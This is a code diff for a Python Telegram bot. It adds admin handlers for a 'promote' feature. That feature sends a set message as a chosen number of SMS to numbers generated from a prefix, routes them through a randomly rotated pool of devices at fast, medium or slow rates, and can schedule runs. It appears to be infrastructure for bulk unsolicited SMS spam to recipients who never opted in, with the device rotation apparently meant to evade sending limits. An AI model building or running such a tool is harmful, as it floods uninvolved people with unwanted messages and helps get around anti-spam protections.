+        return f"~{int(sec)}s" if sec < 60 else f"~{int(sec/60)}m" if sec < 3600 else f"~{sec/3600:.1f}h"
+    try: await cq.message.edit_text(
+        f"{em(EMOJI_ROCKET,'⚡')} <b>Speed</b>\n\nCurrent: <b>{'FAST' if cur==SPEED_FAST else 'SLOW' if cur==SPEED_SLOW else 'MEDIUM'}</b>\nAmount: <b>{amt}</b>\n\n"
+        f"Estimates for {amt} SMS:\n🚀 FAST: {est(SPEED_FAST,amt)}\n⚡ MEDIUM: {est(SPEED_MEDIUM,amt)}\n🐢 SLOW: {est(SPEED_SLOW,amt)}",
+        reply_markup=InlineKeyboardMarkup(inline_keyboard=[
+            [btn("🚀 ғᴀsᴛ","admin:promote:speed:fast",EMOJI_ROCKET,"🚀")],
+            [btn("⚡ ᴍᴇᴅɪᴜᴍ","admin:promote:speed:medium",EMOJI_STAR,"⚡")],
+            [btn("🐢 sʟᴏᴡ","admin:promote:speed:slow",EMOJI_PHONE,"🐢")],
+            [btn("ʙᴀᴄᴋ","admin:promote:menu",EMOJI_GEAR,"🔙")]]),
+        parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data.startswith("admin:promote:speed:"))
+async def p_speed_set(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    sk = cq.data.split(":")[-1]
+    mp = {"fast":SPEED_FAST,"medium":SPEED_MEDIUM,"slow":SPEED_SLOW}
+    if sk not in mp: await cq.answer("❌", show_alert=True); return
+    d.setdefault("promote", {})["speed"] = mp[sk]; save(d)
+    await cq.answer(f"✅ {'FAST' if sk=='fast' else 'SLOW' if sk=='slow' else 'MEDIUM'}")
+    try: await cq.message.edit_text(promote_text(load()), reply_markup=promote_kb(), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "admin:promote:reset")
+async def p_reset(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    d["promote"] = {"demo_number":"","message":"","example_prefix":"","amount":0,"speed":SPEED_MEDIUM}
+    save(d); await cq.answer("🗑 Reset!", show_alert=True)
+    try: await cq.message.edit_text(promote_text(load()), reply_markup=promote_kb(), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "admin:promote:test")
+async def p_test(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    p = d.get("promote", {}); demo = p.get("demo_number",""); msgt = p.get("message","")
+    if not demo or not msgt: await cq.answer("❌ Demo + msg set karo!", show_alert=True); return
+    devices = get_cached_devices()
+    if not devices: await cq.answer("⚠️ Refresh first!", show_alert=True); return
+    fb_count = len({dv["fb_id"] for dv in devices})
+    await cq.answer(f"🧪 Sending via random device...")
+    ok, dev = await send_via_random(demo, msgt, devices, 5)
+    if ok and dev:
+        await cq.message.answer(
+            f"{em(EMOJI_CHECK,'✅')} <b>Test sent!</b>\n\n📞 <code>{demo}</code>\n"
+            f"📱 {dev['dev_name']}\n🔥 {dev.get('fb_label','?')[:25]}\n"
+            f"🎲 Pool: <b>{len(devices)}</b> devices",
+            reply_markup=promote_kb(), parse_mode="HTML")
+    else:
+        await cq.message.answer(f"{em(EMOJI_CROSS,'❌')} Test failed! Tried 5 devices.",
+            reply_markup=promote_kb(), parse_mode="HTML")
+
+@R.callback_query(F.data == "admin:promote:run")
+async def p_run(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    p = d.get("promote", {})
+    if not (p.get("demo_number") and p.get("message") and p.get("example_prefix") and p.get("amount",0) > 0):
+        await cq.answer("❌ Complete settings first!", show_alert=True); return
+    if not get_cached_devices(): await cq.answer("⚠️ Refresh first!", show_alert=True); return
+    await state.clear()
+    sp = p.get("speed", SPEED_MEDIUM)
+    sp_lbl = "🚀 FAST" if sp == SPEED_FAST else "🐢 SLOW" if sp == SPEED_SLOW else "⚡ MEDIUM"
+    try: await cq.message.edit_text(
+        f"{em(EMOJI_ROCKET,'🚀')} <b>Start Promote</b>\n\n"
+        f"📞 Demo: <code>{p['demo_number']}</code>\n"
+        f"🔢 Prefix: <code>{p['example_prefix']}XXXX</code>\n"
+        f"🔢 Amount: <b>{p['amount']}</b> SMS\n"
+        f"⚡ Speed: <b>{sp_lbl}</b>\n\n<b>Kab?</b>",
+        reply_markup=InlineKeyboardMarkup(inline_keyboard=[
+            [btn("🚀 ɴᴏᴡ","admin:promote:run_now",EMOJI_ROCKET,"🚀")],
+            [btn("⏰ sᴄʜᴇᴅᴜʟᴇ","admin:promote:run_schedule",EMOJI_BELL,"⏰")],
+            [btn("ʙᴀᴄᴋ","admin:promote:menu",EMOJI_GEAR,"🔙")]]),
+        parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "admin:promote:run_now")
+async def p_now(cq, state):
+    d = load(); uid = cq.from_user.id
+    if not is_admin(uid, d): await cq.answer("🚫", show_alert=True); return
+    if uid in USER_SESSIONS:
+        s = USER_SESSIONS[uid]
+        if s.task and not s.task.done(): await cq.answer("⚠️ Already running!", show_alert=True); return
+    p = d.get("promote", {})
+    settings = {"demo":p["demo_number"],"message":p["message"],"prefix":p["example_prefix"],
+                "amount":p["amount"],"speed":p.get("speed", SPEED_MEDIUM)}
+    await cq.answer("🚀 Starting...")
+    progress = await cq.message.edit_text(f"🧪 <b>Demo test bhej rahe hain...</b>",
+                                          reply_markup=stop_kb(), parse_mode="HTML")
+    result = await execute_promote(cq.bot, uid, progress, settings)
+    cancelled = result.get("cancelled", False)
+    status_icon = "🛑" if cancelled else "❌" if result.get("error") else "✅"
+    status_text = "STOPPED BY YOU" if cancelled else f"FAILED" if result.get("error") else "COMPLETE"
+    try: await progress.edit_text(
+        f"{status_icon} <b>Promote {status_text}</b>\n━━━━━━━━━━━━━━━━━━\n"
+        f"📊 ʀᴇsᴜʟᴛ:\n  ✅ Sent    : <b>{result.get('sent',0)}</b>\n"
+        f"  ❌ Failed  : <b>{result.get('failed',0)}</b>\n"
+        f"  📈 Total   : <b>{result.get('sent',0)+result.get('failed',0)}</b> / <b>{settings['amount']+1}</b>\n"
+        f"━━━━━━━━━━━━━━━━━━\n"
+        f"📞 <code>{result.get('demo',settings['demo'])}</code>\n"
+        f"🔢 <code>{result.get('prefix',settings['prefix'])}XXXX</code>\n"
+        f"⚡ {sp_lbl if (sp_lbl := ('🚀 FAST' if settings.get('speed')==SPEED_FAST else '🐢 SLOW' if settings.get('speed')==SPEED_SLOW else '⚡ MEDIUM')) else ''}\n"
+        f"🎲 Pool: <b>{result.get('pool',0)}</b> devices\n"
+        f"📱 Used: <b>{result.get('devices_used',0)}</b>",
+        reply_markup=InlineKeyboardMarkup(inline_keyboard=[[btn("🔙 ᴀᴅᴍɪɴ","admin:home",EMOJI_GEAR,"🔙")]]),
+        parse_mode="HTML")
+    except Exception as e: log.error(f"Final: {e}")
+
+@R.callback_query(F.data == "admin:promote:run_schedule")
+async def p_sched(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    await state.set_state(S.promote_schedule_time)
+    now_ist = datetime.now(IST).strftime("%I:%M %p IST")
+    await cq.message.edit_text(
+        f"{em(EMOJI_BELL,'⏰')} <b>Schedule (IST)</b>\n\n"
+        f"Time bhejo:\n• <code>12:00 pm</code>\n• <code>11:30 am</code>\n• <code>23:45</code>\n\n"
+        f"<i>Agar time nikal gaya → kal</i>\n<i>Abhi: {now_ist}</i>",
+        reply_markup=kb([(sc("cancel"), "admin:promote:menu")]), parse_mode="HTML")
+
+@R.message(S.promote_schedule_time)
+async def p_sched_time(msg, state):
+    d = load(); uid = msg.from_user.id
+    if not is_admin(uid, d): await state.clear(); return
+    t_dt = parse_ist(msg.text)
+    if not t_dt: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Invalid. Try: <code>12:00 pm</code>, <code>23:45</code>"); return
+    p = d.get("promote", {})
+    settings = {"demo":p["demo_number"],"message":p["message"],"prefix":p["example_prefix"],
+                "amount":p["amount"],"speed":p.get("speed", SPEED_MEDIUM)}
+    target_ts = int(t_dt.timestamp())
+    d.setdefault("promote_schedules", {})[str(uid)] = {
+        "target_ts":target_ts,"settings":settings,"created_at":int(time.time())}
+    save(d)
+    if uid in PROMOTE_SCHEDULE_TASKS and not PROMOTE_SCHEDULE_TASKS[uid].done():
+        PROMOTE_SCHEDULE_TASKS[uid].cancel()
+    PROMOTE_SCHEDULE_TASKS[uid] = asyncio.create_task(scheduled_worker(msg.bot, uid, target_ts, settings))
+    await state.clear()
+    wait = target_ts - int(time.time()); h = wait // 3600; m = (wait % 3600) // 60
+    sp = settings.get("speed", SPEED_MEDIUM)
+    sp_lbl = "🚀 FAST" if sp == SPEED_FAST else "🐢 SLOW" if sp == SPEED_SLOW else "⚡ MEDIUM"
+    await msg.answer(
+        f"{em(EMOJI_CHECK,'✅')} <b>Scheduled!</b>\n━━━━━━━━━━━━━━━━━━\n"
+        f"⏰ <b>{fmt_ist(t_dt)}</b>\n⌛ In: <b>{h}h {m}m</b>\n"
+        f"📞 <code>{settings['demo']}</code>\n"
+        f"🔢 <code>{settings['prefix']}XXXX</code>\n"
+        f"🔢 Amount: <b>{settings['amount']}</b>\n"
+        f"⚡ Speed: <b>{sp_lbl}</b>\n"
+        f"━━━━━━━━━━━━━━━━━━\n<i>Bot auto-start karega.</i>",
+        reply_markup=promote_kb(), parse_mode="HTML")
+
+@R.callback_query(F.data == "admin:promote:schedules")
+async def p_scheds(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    scheds = d.get("promote_schedules", {})
+    if not scheds:
+        try: await cq.message.edit_text(f"{em(EMOJI_BELL,'⏰')} <b>Schedules</b>\n\n❌ None",
+            reply_markup=kb([(sc("back"), "admin:promote:menu")]), parse_mode="HTML")
+        except: pass
+        return
+    lines = [f"{em(EMOJI_BELL,'⏰')} <b>Schedules</b>\n"]
+    rows = []
+    for uid_str, sc_ in scheds.items():
+        t_dt = datetime.fromtimestamp(sc_["target_ts"], IST)
+        s = sc_.get("settings", {})
+        rem = sc_["target_ts"] - int(time.time()); h, m = rem // 3600, (rem % 3600) // 60
+        lines.append(f"\n👤 <code>{uid_str}</code>\n  ⏰ {fmt_ist(t_dt)}\n  ⌛ {h}h {m}m\n  🔢 {s.get('amount','?')} SMS")
+        rows.append([btn(f"❌ ᴄᴀɴᴄᴇʟ {uid_str}", f"admin:promote:cancel:{uid_str}", EMOJI_CROSS, "❌")])
+    rows.append([btn("ʙᴀᴄᴋ","admin:promote:menu",EMOJI_GEAR,"🔙")])
+    try: await cq.message.edit_text("\n".join(lines), reply_markup=InlineKeyboardMarkup(inline_keyboard=rows), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data.startswith("admin:promote:cancel:"))
+async def p_cancel(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    tu = cq.data.split(":")[-1]
+    try:
+        ti = int(tu); t = PROMOTE_SCHEDULE_TASKS.get(ti)
+        if t and not t.done(): t.cancel()
+    except: pass
+    d.get("promote_schedules", {}).pop(tu, None); save(d)
+    await cq.answer(f"✅ Cancelled for {tu}", show_alert=True)
+    await p_scheds(cq, state)
+
+# ============ NOOP ============
+@R.callback_query(F.data == "noop")
+async def noop(cq): await cq.answer()
+
+# ============ MAIN ============
+async def main():
+    keep_alive()
+    bot = Bot(token=BOT_TOKEN)
+    dp = Dispatcher(storage=MemoryStorage())
+    dp.include_router(R)
+    dp.shutdown.register(close_http)
+    log.info(f"Bot starting — Owner: {MAIN_OWNER}")
+    await restore_schedules(bot)
+    try:
+        await bot.send_message(MAIN_OWNER, f"{em(EMOJI_ROCKET,'🚀')} <b>Bot Started!</b>\n{_VERSION}\nManual scan mode active.", parse_mode="HTML")
+    except: pass
+    await dp.start_polling(bot)
 
 if __name__ == "__main__":
-    keep_alive()
     asyncio.run(main())
